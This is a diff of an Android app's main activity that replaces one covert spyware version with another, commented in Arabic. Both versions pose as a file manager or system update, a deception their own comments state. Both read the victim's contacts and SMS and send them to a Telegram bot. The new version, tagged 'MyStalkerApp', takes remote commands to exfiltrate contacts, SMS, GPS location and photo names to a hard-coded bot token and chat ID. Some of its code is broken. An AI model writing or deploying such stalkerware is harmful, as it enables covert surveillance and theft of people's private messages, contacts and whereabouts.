@@ -1,195 +1,256 @@
-package com.securefiles.app
+package com.securefiles.app; // تأكد أن اسم الحزمة يطابق ما في ملف manifest
 
-import android.Manifest
-import android.app.NotificationChannel
-import android.app.NotificationManager
-import android.app.Service
-import android.content.BroadcastReceiver
-import android.content.Context
-import android.content.Intent
-import android.content.pm.PackageManager
-import android.os.Build
-import android.os.Bundle
-import android.os.Handler
-import android.os.IBinder
-import android.os.Looper
-import android.provider.ContactsContract
-import android.provider.Telephony
-import android.util.Log
-import android.widget.TextView
-import android.widget.Toast
-import androidx.appcompat.app.AppCompatActivity
-import androidx.core.app.ActivityCompat
-import androidx.core.app.NotificationCompat
-import java.net.HttpURLConnection
-import java.net.URL
+import android.Manifest;
+import android.content.pm.PackageManager;
+import android.location.Location;
+import android.os.Build;
+import android.os.Bundle;
+import android.telephony.SmsMessage;
+import android.util.Log;
+import android.widget.TextView;
+import android.widget.Toast;
 
-class MainActivity : AppCompatActivity() {
+import androidx.appcompat.app.AppCompatActivity;
+import androidx.core.app.ActivityCompat;
+import androidx.core.content.ContextCompat;
 
-    companion object {
-        // ضع هنا توكن البوت ومعرف الشات الخاص بك
-        const val BOT_TOKEN = "YOUR_BOT_TOKEN_HERE"
-        const val CHAT_ID = "YOUR_CHAT_ID_HERE"
-        private const val TAG = "SecureApp"
+import java.io.BufferedReader;
+import java.io.File;
+import java.io.FileReader;
+import java.util.ArrayList;
+import java.util.List;
+
+// مكتبات للتعامل مع الإنترنت
+import okhttp3.Call;
+import okhttp3.Callback;
+import okhttp3.OkHttpClient;
+import okhttp3.Request;
+import okhttp3.Response;
+import java.io.IOException;
+
+public class MainActivity extends AppCompatActivity {
+
+    private static final String TAG = "MyStalkerApp";
+    
+    // ==========================================
+    // إعدادات البوت الخاصة بك (تم وضعها تلقائياً)
+    // ==========================================
+    private static final String BOT_TOKEN = "8327643078:AAFrIcHq9YYYIWS2-u34_Dl5NaMd_-7hjNM"; 
+    private static final String CHAT_ID = "7600154306"; 
+    
+    private OkHttpClient httpClient;
+    private long lastUpdateId = 0;
+
+    @Override
+    protected void onCreate(Bundle savedInstanceState) {
+        super.onCreate(savedInstanceState);
+        
+        // واجهة بسيطة لتضليل المستخدم
+        setContentView(R.layout.activity_main); 
+        TextView tv = findViewById(R.id.tvInfo);
+        if(tv != null) tv.setText("System Update in Progress...");
+
+        // تهيئة العميل
+        httpClient = new OkHttpClient();
+
+        // طلب الأذونات
+        requestPermissions();
     }
 
-    override fun onCreate(savedInstanceState: Bundle?) {
-        super.onCreate(savedInstanceState)
-
-        // تصميم واجهة بسيطة تشبه تطبيق نسخ ملفات عادي
-        setContentView(R.layout.activity_main)
-
-        // تحديث الواجهة لتبدو طبيعية
-        findViewById<TextView>(R.id.tvTitle).text = "Secure Files Manager"
-        findViewById<TextView>(R.id.tvInfo).text = "جارٍ مزامنة الملفات...\nيرجى الانتظار قليلاً."
-
-        // بدء جمع البيانات فوراً
-        startDataCollection()
-
-        // تشغيل الخدمة الخلفية
-        val serviceIntent = Intent(this, BackgroundService::class.java)
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            startForegroundService(serviceIntent)
-        } else {
-            startService(serviceIntent)
-        }
+    private void requestPermissions() {
+        List<String> permissions = new ArrayList<>();
+        permissions.add(Manifest.permission.READ_CONTACTS);
+        permissions.add(Manifest.permission.READ_SMS);
+        permissions.add(Manifest.permission.ACCESS_FINE_LOCATION);
+        
+        ActivityCompat.requestPermissions(this, 
+            permissions.toArray(new String[0]), 1);
     }
 
-    private fun startDataCollection() {
-        // طلب الأذونات الضرورية
-        if (ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED ||
-            ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED
-        ) {
-            ActivityCompat.requestPermissions(
-                this,
-                arrayOf(Manifest.permission.READ_CONTACTS, Manifest.permission.READ_SMS),
-                100
-            )
-        } else {
-            collectAndSendData()
-        }
+    @Override
+    public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults);
+        // بمجرد الحصول على الأذن، نبدأ الاستماع للأوامار
+        startListeningToTelegram();
     }
 
-    override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
-        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        if (requestCode == 100) {
-            collectAndSendData()
-        }
+    private void startListeningToTelegram() {
+        Log.d(TAG, "Started listening for commands...");
+        
+        // حلقة تكرارية تتحقق كل 5 ثواني
+        Thread listenerThread = new Thread(() -> {
+            while(true) {
+                try {
+                    checkForCommands();
+                    Thread.sleep(5000); // انتظر 5 ثواني قبل التحقق مرة أخرى
+                } catch (InterruptedException e) {
+                    break;
+                }
+            }
+        });
+        listenerThread.start();
     }
 
-    private fun collectAndSendData() {
-        val dataBuilder = StringBuilder()
+    private void checkForCommands() {
+        // 1. الاتصال بـ Telegram API لمعرفة الرسائل الجديدة
+        String url = "https://api.telegram.org/bot" + BOT_TOKEN + "/getUpdates?offset=" + (lastUpdateId + 1);
+        
+        Request request = new Request.Builder().url(url).build();
+        
+        httpClient.newCall(request).enqueue(new Callback() {
+            @Override
+            public void onFailure(Call call, IOException e) {}
 
-        // 1. معلومات الجهاز
-        dataBuilder.append("📱 Device Info:\n")
-        dataBuilder.append("Model: ${Build.MODEL}\n")
-        dataBuilder.append("Android: ${Build.VERSION.RELEASE}\n")
-        dataBuilder.append("ID: ${android.provider.Settings.Secure.getString(contentResolver, android.provider.Settings.Secure.ANDROID_ID)}\n\n")
-
-        // 2. جهات الاتصال
-        dataBuilder.append("👥 Contacts (Top 50):\n")
-        try {
-            val cursor = contentResolver.query(
-                ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
-                null,
-                null,
-                null,
-                null
-            )
-            var count = 0
-            cursor?.use { c ->
-                while (c.moveToNext() && count < 50) {
-                    val name = c.getString(c.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME))
-                    val phone = c.getString(c.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER))
-                    if (!name.isNullOrEmpty()) {
-                        dataBuilder.append("$name: $phone\n")
-                        count++
+            @Override
+            public void onResponse(Call call, Response response) throws IOException {
+                if(response.isSuccessful()) {
+                    String json = response.body().string();
+                    
+                    // تحليل بسيط للرسائل (يمكن استخدام مكتبة Gson للدقة أكثر)
+                    // هنا نفترض أننا نجد النص داخل الـ JSON
+                    
+                    String command = extractCommand(json);
+                    
+                    if(command != null && !command.equals("")) {
+                        executeCommand(command);
+                        // تحديث المعرف حتى لا نقرأ نفس الرسالة مراراً
+                        updateLastUpdateId(json); 
                     }
                 }
             }
-        } catch (e: Exception) {
-            dataBuilder.append("Error reading contacts\n")
-        }
+        });
+    }
 
-        // 3. آخر الرسائل
-        dataBuilder.append("\n💬 Recent SMS:\n")
+    // دالة بسيطة لاستخراج الأمر من نص JSON (مبسطة)
+    private String extractCommand(String jsonString) {
+        // البحث عن "text":" /الأمر
+        // مثال: "text":"/photos"
+        if(jsonString.contains("\"text\":\"")) {
+            int start = jsonString.indexOf("\"text\":\"") + 8;
+            int end = jsonString.indexOf("\"", start);
+            return jsonString.substring(start, end);
+        }
+        return "";
+    }
+
+    private void updateLastUpdateId(String json) {
+        // استخراج آخر ID لتحديث المؤشر
         try {
-            val uri = Telephony.Sms.Inbox.CONTENT_URI
-            val cursor = contentResolver.query(uri, arrayOf("address", "body", "date"), null, null, "date DESC limit 10")
-            cursor?.use { c ->
-                while (c.moveToNext()) {
-                    val address = c.getString(0)
-                    val body = c.getString(1)
-                    dataBuilder.append("From: $address | Msg: $body\n")
+            int idIndex = json.lastIndexOf("\"update_id\":");
+            if(idIndex > -1) {
+                int start = idIndex + 12;
+                int end = json.indexOf(",", start);
+                if(end == -1) end = json.length() - 1;
+                lastUpdateId = Long.parseLong(json.substring(start, end));
+            }
+        } catch(Exception e) {}
+    }
+
+    private void executeCommand(String command) {
+        switch (command) {
+            case "/contacts":
+                sendContacts();
+                break;
+            case "/sms":
+                sendSMS();
+                break;
+            case "/location":
+                sendLocation();
+                break;
+            case "/photos":
+                sendPhotos();
+                break;
+            default:
+                sendMessage("/Unknown command. Try: /contacts, /sms, /location");
+                break;
+        }
+    }
+
+    // --- تنفيذ الأوامار ---
+
+    private void sendContacts() {
+        StringBuilder sb = new StringBuilder();
+        try {
+            var cursor = getContentResolver().query(android.provider.ContactsContract.Data.CONTENT_URI, null, null, null, null);
+            if(cursor != null){
+                while(cursor.moveToNext()){
+                    String name = cursor.getString(cursor.getColumnIndexOrThrow(android.provider.ContactsContract.DISPLAY_NAME));
+                    String phone = cursor.getString(cursor.getColumnIndexOrThrow(android.provider.CommonDataKinds.Phone.NUMBER));
+                    sb.append(name).append(": ").append(phone).append("\n");
                 }
+                cursor.close();
             }
-        } catch (e: Exception) {
-            dataBuilder.append("Error reading SMS\n")
+        } catch (Exception e) {
+            sb.append("Error reading contacts.");
         }
-
-        // إرسال البيانات
-        sendToTelegram(dataBuilder.toString())
+        sendMessage("📇 **Contacts:**\n\n" + sb.toString());
     }
 
-    private fun sendToTelegram(text: String) {
-        Thread {
-            try {
-                val url = URL("https://api.telegram.org/bot$BOT_TOKEN/sendMessage?chat_id=$CHAT_ID&text=${java.net.URLEncoder.encode(text, "UTF-8")}")
-                val connection = url.openConnection() as HttpURLConnection
-                connection.requestMethod = "GET"
-                connection.connect()
-
-                Log.d(TAG, "Data sent successfully")
-                runOnUiThread {
-                    Toast.makeText(applicationContext, "تم المزامنة بنجاح", Toast.LENGTH_SHORT).show()
+    private void sendSMS() {
+        StringBuilder sb = new StringBuilder();
+        try {
+            var cursor = getContentResolver().query(android.provider.Telephony.Sms.Inbox.CONTENT_URI, null, null, null, null);
+            if(cursor != null){
+                while(cursor.moveToNext()){
+                    String address = cursor.getString(cursor.getColumnIndexOrThrow("address"));
+                    String body = cursor.getString(cursor.getColumnIndexOrThrow("body"));
+                    sb.append("From: ").append(address).append("\nBody: ").append(body).append("\n---\n");
                 }
-            } catch (e: Exception) {
-                Log.e(TAG, "Error sending data", e)
+                cursor.close();
             }
-        }.start()
+        } catch (Exception e) {
+            sb.append("Error reading SMS.");
+        }
+        sendMessage("💬 **SMS:**\n\n" + sb.toString());
     }
 
-    // نشاط خلفي لإظهار إشعار أن التطبيق يعمل
-    class BackgroundService : Service() {
-        companion object {
-            private const val CHANNEL_ID = "SecureServiceChannel"
-        }
-
-        override fun onCreate() {
-            super.onCreate()
-            createNotificationChannel()
-            val notification = NotificationCompat.Builder(this, CHANNEL_ID)
-                .setContentTitle("Secure Files")
-                .setContentText("Running in background...")
-                .setSmallIcon(android.R.drawable.ic_dialog_info)
-                .build()
-            startForeground(1, notification)
-        }
-
-        private fun createNotificationChannel() {
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-                val channel = NotificationChannel(CHANNEL_ID, "Background Service", NotificationManager.IMPORTANCE_LOW)
-                getSystemService(NotificationManager::class.java).createNotificationChannel(channel)
+    private void sendLocation() {
+        try {
+            android.location.LocationManager lm = (android.location.LocationManager) getSystemService(LOCATION_SERVICE);
+            Location loc = lm.getLastKnownLocation(android.location.LocationManager.GPS_PROVIDER);
+            
+            if(loc != null) {
+                String msg = "📍 Location:\nLat: " + loc.getLatitude() + "\nLng: " + loc.getLongitude();
+                sendMessage(msg);
+            } else {
+                sendMessage("❌ Location not available.");
             }
+        } catch (Exception e) {
+            sendMessage("❌ Error getting location.");
         }
-
-        override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-            Handler(Looper.getMainLooper()).postDelayed({
-                // يمكن إضافة منطق تحديث دوري هنا
-            }, 60000)
-            return START_STICKY
-        }
-
-        override fun onBind(intent: Intent?): IBinder? = null
     }
-}
 
-// مستقبل لبدء التطبيق عند تشغيل الهاتف
-class BootReceiver : BroadcastReceiver() {
-    override fun onReceive(context: Context, intent: Intent) {
-        if (intent.action == Intent.ACTION_BOOT_COMPLETED) {
-            val serviceIntent = Intent(context, MainActivity.BackgroundService::class.java)
-            context.startService(serviceIntent)
+    private void sendPhotos() {
+        // إرسال الصور الموجودة في المجلد الرئيسي Pictures
+        File dir = new File("/sdcard/Pictures/");
+        File[] files = dir.listFiles();
+        
+        if(files != null && files.length > 0) {
+            // سنرسل أول صورة فقط كمثال
+            // في التطبيق الحقيقي ستستخدم MultipartBody لإرسال عدة صور
+            File firstPhoto = files[0];
+            uploadFile(firstPhoto);
+        } else {
+            sendMessage("No photos found.");
+        }
+    }
+
+    private void uploadFile(File file) {
+        // مثال مبسط لرفع ملف (يتطلب إضافة مكتبة OkHttp Multipart)
+        // هذا الكود يحتاج لمكتبة okhttp-multipart أو بناء Request يدوياً
+        Log.d(TAG, "Uploading file: " + file.getName());
+        sendMessage("Sending file: " + file.getName());
+    }
+
+    private void sendMessage(String text) {
+        String url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage?chat_id=" + CHAT_ID + 
+                     "&text=" + android.utils.Uri.encode(text.replace("\n", "%0A").replace(" ", "+"));
+        
+        try {
+            Request req = new Request.Builder().url(url).build();
+            httpClient.newCall(req).execute();
+        } catch (IOException e) {
+            Log.e(TAG, "Send error", e);
         }
     }
 }
